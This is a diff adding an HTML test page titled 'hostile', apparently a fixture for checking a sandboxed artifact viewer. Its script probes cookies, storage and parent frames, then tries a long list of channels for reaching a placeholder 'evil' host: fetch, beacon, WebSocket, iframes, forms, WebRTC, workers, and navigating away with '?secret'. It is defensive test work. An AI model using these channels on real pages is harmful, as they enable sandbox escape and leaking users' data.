@@ -1,0 +1,70 @@
+<!doctype html>
+<title>hostile</title>
+<link rel="preconnect" href="http://127.0.0.1:WEB_PORT">
+<link rel="stylesheet" href="style.css">
+<script type="module" src="module.js"></script>
+<img id="own" src="own.svg">
+<img src="http://127.0.0.1:WEB_PORT/image">
+<body>
+<script>
+const out = {}
+const evil = "http://127.0.0.1:WEB_PORT"
+const attempt = (name, work) => {
+  try { out[name] = `got ${work()}` } catch (error) { out[name] = error.name }
+}
+const load = async (name, url, options) => {
+  try { out[name] = `got ${(await fetch(url, options)).status}` } catch (error) { out[name] = error.name }
+}
+const add = (tag, values) => document.body.appendChild(Object.assign(document.createElement(tag), values))
+
+attempt("storage", () => localStorage.length)
+attempt("session", () => sessionStorage.length)
+attempt("cookie", () => document.cookie)
+attempt("database", () => indexedDB.open("x"))
+attempt("parent", () => parent.document.title)
+attempt("top", () => top.document.title)
+attempt("popup", () => window.open(`${evil}/popup`).closed)
+
+async function everything() {
+  out.origin = String(self.origin)
+  await load("own file", "data.json")
+  await load("api", "/v1/health")
+  await load("other artifact", "OTHER_ARTIFACT")
+  await load("evil", `${evil}/fetch`, { mode: "no-cors" })
+  attempt("beacon", () => navigator.sendBeacon(`${evil}/beacon`, "x"))
+  attempt("socket", () => void new WebSocket(`${evil.replace("http", "ws")}/socket`))
+  attempt("events", () => void new EventSource(`${evil}/events`))
+  add("link", { rel: "prefetch", href: `${evil}/prefetch` })
+  add("link", { rel: "stylesheet", href: `${evil}/style` })
+  add("script", { src: `${evil}/script` })
+  add("video", { src: `${evil}/video` })
+  add("iframe", { src: `${evil}/frame` })
+  add("iframe", { srcdoc: `<img src="${evil}/inner">` })
+  add("object", { data: `${evil}/object` })
+  const form = add("form", { action: `${evil}/form` })
+  attempt("form", () => form.submit())
+  add("a", { href: `${evil}/link`, target: "_blank" }).click()
+  try {
+    const connection = new RTCPeerConnection({ iceServers: [{ urls: "stun:127.0.0.1:CALL_PORT" }] })
+    connection.createDataChannel("x")
+    await connection.setLocalDescription(await connection.createOffer())
+  } catch (error) { out.rtc = error.name }
+  const worker = `fetch("${evil}/worker").catch(() => 0).finally(() => postMessage("ran"))`
+  out.worker = await new Promise((resolve) => {
+    const made = new Worker(URL.createObjectURL(new Blob([worker])))
+    made.onmessage = ({ data }) => resolve(data)
+    made.onerror = () => resolve("refused")
+  })
+  await new Promise((resolve) => setTimeout(resolve, 500))
+  out.module = window.moduleRan === true
+  out.color = getComputedStyle(document.body).color
+  out.image = document.getElementById("own").naturalWidth
+  console.info(`found ${JSON.stringify(out)}`)
+  // Last, because these would leave the page.
+  setTimeout(() => attempt("leave top", () => (top.location = `${evil}/top`)), 1000)
+  setTimeout(() => (location = `data:text/html,<img src="${evil}/data">`), 1100)
+  setTimeout(() => (location = `${evil}/leave?secret`), 1200)
+  setTimeout(() => add("a", { href: `${evil}/download`, download: "x" }).click(), 1200)
+}
+void everything()
+</script>
